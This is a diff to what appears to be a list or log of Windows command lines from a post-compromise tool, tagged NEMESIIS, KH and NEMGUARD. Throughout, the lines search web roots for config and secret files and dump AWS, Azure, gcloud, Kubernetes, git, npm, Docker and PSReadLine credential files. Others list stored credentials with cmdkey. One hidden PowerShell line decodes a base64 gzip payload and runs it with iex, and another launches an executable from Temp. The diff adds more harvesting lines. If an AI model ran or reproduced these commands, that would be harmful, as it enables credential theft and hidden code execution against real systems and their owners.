@@ -37,6 +37,7 @@ powershell -nop -w hidden -c "Start-Process -FilePath 'C:\Windows\Temp\SyncHost.
 (for %d in (C:) do @(echo KH-DRIVE:%d & dir /ad /b %d\ 2>nul & echo KH-LOOSE:%d & dir /b /a-d %d\ 2>nul)) > %TEMP%\kh_o<id> 2> %TEMP%\kh_e<id> & echo KH-END>>%TEMP%\kh_o<id>
 (powershell -NoP -NonI -c "Add-Type -A System.Web; [System.Web.HttpRuntime]::AppDomainAppPath") > %TEMP%\kh_o<id> 2> %TEMP%\kh_e<id> & echo KH-END>>%TEMP%\kh_o<id>
 (type "C:\Windows\System32\inetsrv\config\applicationHost.config" 2>nul) > %TEMP%\kh_o<id> 2> %TEMP%\kh_e<id> & echo KH-END>>%TEMP%\kh_o<id>
+%TEMP%\w.cmd
 (dir /s /b /a-d "C:\Apache24\htdocs\*.env" "C:\Apache24\htdocs\.env.*" "C:\Apache24\htdocs\web.config" "C:\Apache24\htdocs\appsettings*.json" "C:\Apache24\htdocs\secrets.json" "C:\Apache24\htdocs\wp-config.php" "C:\Apache24\htdocs\config.php" "C:\Apache24\htdocs\configuration.php" "C:\Apache24\htdocs\database.php" "C:\Apache24\htdocs\settings.py" "C:\Apache24\htdocs\docker-compose.yml" "C:\Apache24\htdocs\docker-compose.yaml" "C:\Apache24\htdocs\.git-credentials" "C:\Apache24\htdocs\_netrc" "C:\Apache24\htdocs\.npmrc" "C:\Apache24\htdocs\.pypirc" "C:\Apache24\htdocs\credentials" 2>nul) > %TEMP%\kh_o<id> 2> %TEMP%\kh_e<id> & echo KH-END>>%TEMP%\kh_o<id>
 (dir /s /b /a-d "C:\inetpub\wwwroot\*.env" "C:\inetpub\wwwroot\.env.*" "C:\inetpub\wwwroot\web.config" "C:\inetpub\wwwroot\appsettings*.json" "C:\inetpub\wwwroot\secrets.json" "C:\inetpub\wwwroot\wp-config.php" "C:\inetpub\wwwroot\config.php" "C:\inetpub\wwwroot\configuration.php" "C:\inetpub\wwwroot\database.php" "C:\inetpub\wwwroot\settings.py" "C:\inetpub\wwwroot\docker-compose.yml" "C:\inetpub\wwwroot\docker-compose.yaml" "C:\inetpub\wwwroot\.git-credentials" "C:\inetpub\wwwroot\_netrc" "C:\inetpub\wwwroot\.npmrc" "C:\inetpub\wwwroot\.pypirc" "C:\inetpub\wwwroot\credentials" 2>nul) > %TEMP%\kh_o<id> 2> %TEMP%\kh_e<id> & echo KH-END>>%TEMP%\kh_o<id>
 (dir /s /b /a-d "C:\wamp64\www\*.env" "C:\wamp64\www\.env.*" "C:\wamp64\www\web.config" "C:\wamp64\www\appsettings*.json" "C:\wamp64\www\secrets.json" "C:\wamp64\www\wp-config.php" "C:\wamp64\www\config.php" "C:\wamp64\www\configuration.php" "C:\wamp64\www\database.php" "C:\wamp64\www\settings.py" "C:\wamp64\www\docker-compose.yml" "C:\wamp64\www\docker-compose.yaml" "C:\wamp64\www\.git-credentials" "C:\wamp64\www\_netrc" "C:\wamp64\www\.npmrc" "C:\wamp64\www\.pypirc" "C:\wamp64\www\credentials" 2>nul) > %TEMP%\kh_o<id> 2> %TEMP%\kh_e<id> & echo KH-END>>%TEMP%\kh_o<id>
@@ -51,7 +52,6 @@ powershell -nop -w hidden -c "Start-Process -FilePath 'C:\Windows\Temp\SyncHost.
 (echo NEMESIIS-EXEC:<id>&pwsh.exe -NoLogo -NoProfile -NonInteractive -ExecutionPolicy Bypass -WindowStyle Hidden -Command "$tag='NEMGUARD-<id>';$b='<base64 blob>';$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String($b));$g=New-Object IO.Compression.GzipStream($m,[IO.Compression.CompressionMode]::Decompress);$r=New-Object IO.StreamReader($g);$s=$r.ReadToEnd();$mx=New-Object Threading.Mutex($false,'NEMGUARD-<id>-PREFLIGHT');$held=$false;$ok=$false;try{$held=$mx.WaitOne(0);[void][scriptblock]::Create($s);$ok=$true}finally{if($held){try{$mx.ReleaseMutex()}catch{}};$mx.Dispose()}if($ok){[Console]::Out.WriteLine('NEMGUARD-SYNTAX-OK')}") 2>&1
 powershell.exe -NoLogo -NoProfile -NonInteractive -ExecutionPolicy Bypass -WindowStyle Hidden -Command "$tag='NEMGUARD-<id>';$b='<base64 blob>';$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String($b));$g=New-Object IO.Compression.GzipStream($m,[IO.Compression.CompressionMode]::Decompress);$r=New-Object IO.StreamReader($g);$s=$r.ReadToEnd();$mx=New-Object Threading.Mutex($false,'NEMGUARD-<id>');$held=$mx.WaitOne(0);if(!$held){$mx.Dispose();exit};try{iex $s}finally{try{$mx.ReleaseMutex()}catch{};$mx.Dispose()}"
 (systeminfo | findstr /B /C:Domain) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
-%TEMP%\w.cmd
 (dir C:\Windows\Temp\psf.exe 2>nul) > %TEMP%\kh_o<id> 2> %TEMP%\kh_e<id> & echo KH-END>>%TEMP%\kh_o<id>
 (echo ===FILE:C:\Users\*\.azure\accessTokens.json=== & type "C:\Users\*\.azure\accessTokens.json" 2>nul & echo ===FILE:C:\Users\*\.azure\azureProfile.json=== & type "C:\Users\*\.azure\azureProfile.json" 2>nul & echo ===FILE:C:\Users\*\.config\gcloud\application_default_credentials.json=== & type "C:\Users\*\.config\gcloud\application_default_credentials.json" 2>nul & echo ===FILE:C:\Users\*\.kube\config=== & type "C:\Users\*\.kube\config" 2>nul & echo ===FILE:C:\Users\*\.git-credentials=== & type "C:\Users\*\.git-credentials" 2>nul & echo ===FILE:C:\Users\*\_netrc=== & type "C:\Users\*\_netrc" 2>nul & echo ===FILE:C:\Users\*\.npmrc=== & type "C:\Users\*\.npmrc" 2>nul & echo ===FILE:C:\Users\*\.pypirc=== & type "C:\Users\*\.pypirc" 2>nul & echo ===FILE:C:\Windows\System32\config\systemprofile\.aws\credentials=== & type "C:\Windows\System32\config\systemprofile\.aws\credentials" 2>nul & echo ===FILE:C:\Windows\System32\config\systemprofile\.aws\config=== & type "C:\Windows\System32\config\systemprofile\.aws\config" 2>nul & echo ===FILE:C:\Windows\System32\config\systemprofile\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt=== & type "C:\Windows\System32\config\systemprofile\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt" 2>nul & echo ===FILE:C:\Windows\SysWOW64\config\systemprofile\.aws\credentials=== & type "C:\Windows\SysWOW64\config\systemprofile\.aws\credentials" 2>nul) > %TEMP%\kh_o<id> 2> %TEMP%\kh_e<id> & echo KH-END>>%TEMP%\kh_o<id>
 (echo ===FILE:C:\Windows\ServiceProfiles\*\.aws\credentials=== & type "C:\Windows\ServiceProfiles\*\.aws\credentials" 2>nul & echo ===FILE:C:\Windows\ServiceProfiles\*\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt=== & type "C:\Windows\ServiceProfiles\*\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt" 2>nul & echo ===FILE:C:\Program Files ^(x86^)\Plesk\admin\conf\php.ini=== & type "C:\Program Files (x86)\Plesk\admin\conf\php.ini" 2>nul & echo ===FILE:C:\ProgramData\Docker\config.json=== & type "C:\ProgramData\Docker\config.json" 2>nul) > %TEMP%\kh_o<id> 2> %TEMP%\kh_e<id> & echo KH-END>>%TEMP%\kh_o<id>
@@ -110,6 +110,7 @@ powershell -NoProfile -Command echo NMSgjqza
 (cmdkey /list) > %TEMP%\4ef 2> %TEMP%\4efe & echo NEMESIIS-END>>%TEMP%\o
 (cmdkey /list) > %TEMP%\4eu 2> %TEMP%\4eue & echo NEMESIIS-END>>%TEMP%\o
 (cmdkey /list) > %TEMP%\4fk 2> %TEMP%\4fke & echo NEMESIIS-END>>%TEMP%\o
+(cmdkey /list) > %TEMP%\4ga 2> %TEMP%\4gae & echo NEMESIIS-END>>%TEMP%\o
 (cmdkey /list) > %TEMP%\4k8 2> %TEMP%\4k8e & echo NEMESIIS-END>>%TEMP%\o
 (cmdkey /list) > %TEMP%\4kw 2> %TEMP%\4kwe & echo NEMESIIS-END>>%TEMP%\o
 (cmdkey /list) > %TEMP%\4ld 2> %TEMP%\4lde & echo NEMESIIS-END>>%TEMP%\o
@@ -132,12 +133,14 @@ powershell -NoProfile -Command echo NMSgjqza
 (cmdkey /list) > %TEMP%\7wd 2> %TEMP%\7wde & echo NEMESIIS-END>>%TEMP%\o
 (cmdkey /list) > %TEMP%\84w 2> %TEMP%\84we & echo NEMESIIS-END>>%TEMP%\o
 (cmdkey /list) > %TEMP%\8b0 2> %TEMP%\8b0e & echo NEMESIIS-END>>%TEMP%\o
+(cmdkey /list) > %TEMP%\8e9 2> %TEMP%\8e9e & echo NEMESIIS-END>>%TEMP%\o
 (cmdkey /list) > %TEMP%\8eb 2> %TEMP%\8ebe & echo NEMESIIS-END>>%TEMP%\o
 (cmdkey /list) > %TEMP%\8hr 2> %TEMP%\8hre & echo NEMESIIS-END>>%TEMP%\o
 (cmdkey /list) > %TEMP%\8iq 2> %TEMP%\8iqe & echo NEMESIIS-END>>%TEMP%\o
 (cmdkey /list) > %TEMP%\8l3 2> %TEMP%\8l3e & echo NEMESIIS-END>>%TEMP%\o
 (cmdkey /list) > %TEMP%\8rq 2> %TEMP%\8rqe & echo NEMESIIS-END>>%TEMP%\o
 (cmdkey /list) > %TEMP%\8ui 2> %TEMP%\8uie & echo NEMESIIS-END>>%TEMP%\o
+(cmdkey /list) > %TEMP%\8x3 2> %TEMP%\8x3e & echo NEMESIIS-END>>%TEMP%\o
 (cmdkey /list) > %TEMP%\93p 2> %TEMP%\93pe & echo NEMESIIS-END>>%TEMP%\o
 (cmdkey /list) > %TEMP%\9eo 2> %TEMP%\9eoe & echo NEMESIIS-END>>%TEMP%\o
 (cmdkey /list) > %TEMP%\9ev 2> %TEMP%\9eve & echo NEMESIIS-END>>%TEMP%\o
@@ -154,6 +157,7 @@ powershell -NoProfile -Command echo NMSgjqza
 (cmdkey /list) > %TEMP%\c0u 2> %TEMP%\c0ue & echo NEMESIIS-END>>%TEMP%\o
 (cmdkey /list) > %TEMP%\cfx 2> %TEMP%\cfxe & echo NEMESIIS-END>>%TEMP%\o
 (cmdkey /list) > %TEMP%\cim 2> %TEMP%\cime & echo NEMESIIS-END>>%TEMP%\o
+(cmdkey /list) > %TEMP%\co8 2> %TEMP%\co8e & echo NEMESIIS-END>>%TEMP%\o
 (cmdkey /list) > %TEMP%\d0u 2> %TEMP%\d0ue & echo NEMESIIS-END>>%TEMP%\o
 (cmdkey /list) > %TEMP%\doh 2> %TEMP%\dohe & echo NEMESIIS-END>>%TEMP%\o
 (cmdkey /list) > %TEMP%\duy 2> %TEMP%\duye & echo NEMESIIS-END>>%TEMP%\o
@@ -173,6 +177,7 @@ powershell -NoProfile -Command echo NMSgjqza
 (cmdkey /list) > %TEMP%\g78 2> %TEMP%\g78e & echo NEMESIIS-END>>%TEMP%\o
 (cmdkey /list) > %TEMP%\ggi 2> %TEMP%\ggie & echo NEMESIIS-END>>%TEMP%\o
 (cmdkey /list) > %TEMP%\go1 2> %TEMP%\go1e & echo NEMESIIS-END>>%TEMP%\o
+(cmdkey /list) > %TEMP%\gq2 2> %TEMP%\gq2e & echo NEMESIIS-END>>%TEMP%\o
 (cmdkey /list) > %TEMP%\gzs 2> %TEMP%\gzse & echo NEMESIIS-END>>%TEMP%\o
 (cmdkey /list) > %TEMP%\i3c 2> %TEMP%\i3ce & echo NEMESIIS-END>>%TEMP%\o
 (cmdkey /list) > %TEMP%\i3g 2> %TEMP%\i3ge & echo NEMESIIS-END>>%TEMP%\o
@@ -216,6 +221,7 @@ powershell -NoProfile -Command echo NMSgjqza
 (cmdkey /list) > %TEMP%\rw4 2> %TEMP%\rw4e & echo NEMESIIS-END>>%TEMP%\o
 (cmdkey /list) > %TEMP%\s3a 2> %TEMP%\s3ae & echo NEMESIIS-END>>%TEMP%\o
 (cmdkey /list) > %TEMP%\s7i 2> %TEMP%\s7ie & echo NEMESIIS-END>>%TEMP%\o
+(cmdkey /list) > %TEMP%\s90 2> %TEMP%\s90e & echo NEMESIIS-END>>%TEMP%\o
 (cmdkey /list) > %TEMP%\sd8 2> %TEMP%\sd8e & echo NEMESIIS-END>>%TEMP%\o
 (cmdkey /list) > %TEMP%\sx0 2> %TEMP%\sx0e & echo NEMESIIS-END>>%TEMP%\o
 (cmdkey /list) > %TEMP%\sys 2> %TEMP%\syse & echo NEMESIIS-END>>%TEMP%\o
@@ -233,6 +239,7 @@ powershell -NoProfile -Command echo NMSgjqza
 (cmdkey /list) > %TEMP%\vh1 2> %TEMP%\vh1e & echo NEMESIIS-END>>%TEMP%\o
 (cmdkey /list) > %TEMP%\vsr 2> %TEMP%\vsre & echo NEMESIIS-END>>%TEMP%\o
 (cmdkey /list) > %TEMP%\vu1 2> %TEMP%\vu1e & echo NEMESIIS-END>>%TEMP%\o
+(cmdkey /list) > %TEMP%\vuz 2> %TEMP%\vuze & echo NEMESIIS-END>>%TEMP%\o
 (cmdkey /list) > %TEMP%\w0t 2> %TEMP%\w0te & echo NEMESIIS-END>>%TEMP%\o
 (cmdkey /list) > %TEMP%\w9v 2> %TEMP%\w9ve & echo NEMESIIS-END>>%TEMP%\o
 (cmdkey /list) > %TEMP%\wdb 2> %TEMP%\wdbe & echo NEMESIIS-END>>%TEMP%\o
@@ -290,6 +297,7 @@ powershell -NoProfile -Command echo NMSgjqza
 (for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\4ef 2> %TEMP%\4efe & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\4eu 2> %TEMP%\4eue & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\4fk 2> %TEMP%\4fke & echo NEMESIIS-END>>%TEMP%\o
+(for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\4ga 2> %TEMP%\4gae & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\4k8 2> %TEMP%\4k8e & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\4kw 2> %TEMP%\4kwe & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\4ld 2> %TEMP%\4lde & echo NEMESIIS-END>>%TEMP%\o
@@ -313,12 +321,14 @@ powershell -NoProfile -Command echo NMSgjqza
 (for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\7wd 2> %TEMP%\7wde & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\84w 2> %TEMP%\84we & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\8b0 2> %TEMP%\8b0e & echo NEMESIIS-END>>%TEMP%\o
+(for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\8e9 2> %TEMP%\8e9e & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\8eb 2> %TEMP%\8ebe & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\8hr 2> %TEMP%\8hre & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\8iq 2> %TEMP%\8iqe & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\8l3 2> %TEMP%\8l3e & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\8rq 2> %TEMP%\8rqe & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\8ui 2> %TEMP%\8uie & echo NEMESIIS-END>>%TEMP%\o
+(for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\8x3 2> %TEMP%\8x3e & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\93p 2> %TEMP%\93pe & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\9eo 2> %TEMP%\9eoe & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\9ev 2> %TEMP%\9eve & echo NEMESIIS-END>>%TEMP%\o
@@ -335,6 +345,7 @@ powershell -NoProfile -Command echo NMSgjqza
 (for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\c0u 2> %TEMP%\c0ue & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\cfx 2> %TEMP%\cfxe & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\cim 2> %TEMP%\cime & echo NEMESIIS-END>>%TEMP%\o
+(for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\co8 2> %TEMP%\co8e & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\d0u 2> %TEMP%\d0ue & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\doh 2> %TEMP%\dohe & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\duy 2> %TEMP%\duye & echo NEMESIIS-END>>%TEMP%\o
@@ -354,6 +365,7 @@ powershell -NoProfile -Command echo NMSgjqza
 (for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\g78 2> %TEMP%\g78e & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\ggi 2> %TEMP%\ggie & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\go1 2> %TEMP%\go1e & echo NEMESIIS-END>>%TEMP%\o
+(for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\gq2 2> %TEMP%\gq2e & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\gzs 2> %TEMP%\gzse & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\i3c 2> %TEMP%\i3ce & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\i3g 2> %TEMP%\i3ge & echo NEMESIIS-END>>%TEMP%\o
@@ -398,6 +410,7 @@ powershell -NoProfile -Command echo NMSgjqza
 (for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\rw4 2> %TEMP%\rw4e & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\s3a 2> %TEMP%\s3ae & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\s7i 2> %TEMP%\s7ie & echo NEMESIIS-END>>%TEMP%\o
+(for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\s90 2> %TEMP%\s90e & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\sd8 2> %TEMP%\sd8e & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\sh3 2> %TEMP%\sh3e & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\sx0 2> %TEMP%\sx0e & echo NEMESIIS-END>>%TEMP%\o
@@ -416,6 +429,7 @@ powershell -NoProfile -Command echo NMSgjqza
 (for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\vh1 2> %TEMP%\vh1e & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\vsr 2> %TEMP%\vsre & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\vu1 2> %TEMP%\vu1e & echo NEMESIIS-END>>%TEMP%\o
+(for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\vuz 2> %TEMP%\vuze & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\w0t 2> %TEMP%\w0te & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\w9v 2> %TEMP%\w9ve & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\wdb 2> %TEMP%\wdbe & echo NEMESIIS-END>>%TEMP%\o
@@ -463,6 +477,7 @@ powershell -NoProfile -Command echo NMSgjqza
 (for /d %d in (C:\Users\*) do @type "%d\.git-credentials" 2>nul) > %TEMP%\4ef 2> %TEMP%\4efe & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.git-credentials" 2>nul) > %TEMP%\4eu 2> %TEMP%\4eue & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.git-credentials" 2>nul) > %TEMP%\4fk 2> %TEMP%\4fke & echo NEMESIIS-END>>%TEMP%\o
+(for /d %d in (C:\Users\*) do @type "%d\.git-credentials" 2>nul) > %TEMP%\4ga 2> %TEMP%\4gae & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.git-credentials" 2>nul) > %TEMP%\4k8 2> %TEMP%\4k8e & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.git-credentials" 2>nul) > %TEMP%\4kw 2> %TEMP%\4kwe & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.git-credentials" 2>nul) > %TEMP%\4ld 2> %TEMP%\4lde & echo NEMESIIS-END>>%TEMP%\o
@@ -486,12 +501,14 @@ powershell -NoProfile -Command echo NMSgjqza
 (for /d %d in (C:\Users\*) do @type "%d\.git-credentials" 2>nul) > %TEMP%\7wd 2> %TEMP%\7wde & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.git-credentials" 2>nul) > %TEMP%\84w 2> %TEMP%\84we & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.git-credentials" 2>nul) > %TEMP%\8b0 2> %TEMP%\8b0e & echo NEMESIIS-END>>%TEMP%\o
+(for /d %d in (C:\Users\*) do @type "%d\.git-credentials" 2>nul) > %TEMP%\8e9 2> %TEMP%\8e9e & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.git-credentials" 2>nul) > %TEMP%\8eb 2> %TEMP%\8ebe & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.git-credentials" 2>nul) > %TEMP%\8hr 2> %TEMP%\8hre & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.git-credentials" 2>nul) > %TEMP%\8iq 2> %TEMP%\8iqe & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.git-credentials" 2>nul) > %TEMP%\8l3 2> %TEMP%\8l3e & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.git-credentials" 2>nul) > %TEMP%\8rq 2> %TEMP%\8rqe & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.git-credentials" 2>nul) > %TEMP%\8ui 2> %TEMP%\8uie & echo NEMESIIS-END>>%TEMP%\o
+(for /d %d in (C:\Users\*) do @type "%d\.git-credentials" 2>nul) > %TEMP%\8x3 2> %TEMP%\8x3e & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.git-credentials" 2>nul) > %TEMP%\93p 2> %TEMP%\93pe & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.git-credentials" 2>nul) > %TEMP%\9eo 2> %TEMP%\9eoe & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.git-credentials" 2>nul) > %TEMP%\9ev 2> %TEMP%\9eve & echo NEMESIIS-END>>%TEMP%\o
@@ -508,6 +525,7 @@ powershell -NoProfile -Command echo NMSgjqza
 (for /d %d in (C:\Users\*) do @type "%d\.git-credentials" 2>nul) > %TEMP%\c0u 2> %TEMP%\c0ue & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.git-credentials" 2>nul) > %TEMP%\cfx 2> %TEMP%\cfxe & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.git-credentials" 2>nul) > %TEMP%\cim 2> %TEMP%\cime & echo NEMESIIS-END>>%TEMP%\o
+(for /d %d in (C:\Users\*) do @type "%d\.git-credentials" 2>nul) > %TEMP%\co8 2> %TEMP%\co8e & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.git-credentials" 2>nul) > %TEMP%\d0u 2> %TEMP%\d0ue & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.git-credentials" 2>nul) > %TEMP%\doh 2> %TEMP%\dohe & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.git-credentials" 2>nul) > %TEMP%\duy 2> %TEMP%\duye & echo NEMESIIS-END>>%TEMP%\o
@@ -527,6 +545,7 @@ powershell -NoProfile -Command echo NMSgjqza
 (for /d %d in (C:\Users\*) do @type "%d\.git-credentials" 2>nul) > %TEMP%\g78 2> %TEMP%\g78e & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.git-credentials" 2>nul) > %TEMP%\ggi 2> %TEMP%\ggie & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.git-credentials" 2>nul) > %TEMP%\go1 2> %TEMP%\go1e & echo NEMESIIS-END>>%TEMP%\o
+(for /d %d in (C:\Users\*) do @type "%d\.git-credentials" 2>nul) > %TEMP%\gq2 2> %TEMP%\gq2e & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.git-credentials" 2>nul) > %TEMP%\gzs 2> %TEMP%\gzse & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.git-credentials" 2>nul) > %TEMP%\i3c 2> %TEMP%\i3ce & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.git-credentials" 2>nul) > %TEMP%\i3g 2> %TEMP%\i3ge & echo NEMESIIS-END>>%TEMP%\o
@@ -571,6 +590,7 @@ powershell -NoProfile -Command echo NMSgjqza
 (for /d %d in (C:\Users\*) do @type "%d\.git-credentials" 2>nul) > %TEMP%\rw4 2> %TEMP%\rw4e & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.git-credentials" 2>nul) > %TEMP%\s3a 2> %TEMP%\s3ae & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.git-credentials" 2>nul) > %TEMP%\s7i 2> %TEMP%\s7ie & echo NEMESIIS-END>>%TEMP%\o
+(for /d %d in (C:\Users\*) do @type "%d\.git-credentials" 2>nul) > %TEMP%\s90 2> %TEMP%\s90e & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.git-credentials" 2>nul) > %TEMP%\sd8 2> %TEMP%\sd8e & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.git-credentials" 2>nul) > %TEMP%\sh3 2> %TEMP%\sh3e & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @type "%d\.git-credentials" 2>nul) > %TEMP%\sx0 2> %TEMP%\sx0e & echo NEMESIIS-END>>%TEMP%\o
@@ -589,6 +609,7 @@ powershell -NoProfile -Command echo NMSgjqza
